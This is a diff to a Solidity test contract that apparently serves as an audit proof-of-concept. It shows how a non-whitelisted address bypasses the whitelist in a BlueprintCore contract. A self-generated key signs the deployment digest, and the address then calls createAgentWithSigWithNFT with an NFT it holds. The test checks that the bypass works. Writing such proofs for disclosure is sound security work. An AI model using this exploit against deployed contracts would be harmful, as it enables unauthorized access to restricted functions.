@@ -7,26 +7,31 @@ contract Exploit_485_L01_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        address attacker = address(0xBEEF);
-        _attacker(attacker);
-
         MockERC721 nft = new MockERC721();
-        nft.mint(attacker, 1);
         blueprint.setNFTContractAddress(address(nft));
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
+        uint256 pk = 0xA11CE;
+        address signer = vm.addr(pk);
+        nft.mint(signer, 1);
 
-        bytes32 pid = keccak256("nonWhitelistedProject");
-        bytes memory data = abi.encodeWithSelector(
-            bytes4(keccak256("createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)")),
-            pid,
-            "base64Proposal",
-            address(0),
-            "serverURL",
-            uint256(1)
+        assertFalse(blueprint.isWhitelistUser(signer), "signer unexpectedly whitelisted");
+
+        bytes32 pid = keccak256("bypass-project");
+        string memory proposal = "base64Proposal";
+        string memory serverURL = "app.crestal.network";
+
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+
+        bytes memory data = abi.encodeCall(
+            BlueprintCore.createAgentWithSigWithNFT,
+            (pid, proposal, address(0), serverURL, sig, 1)
         );
 
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-        assertTrue(ok, "bypass failed: whitelist enforced");
+        bool ok = _bypass("nonWhitelistedSignedNFTCreateAgent", address(blueprint), data);
+        assertTrue(ok, "signed NFT path did not bypass whitelist");
+
+        assertEq(uint256(blueprint.nftTokenIdMap(1)), uint256(BlueprintCore.Status.Pickup), "NFT not marked used");
     }
 }
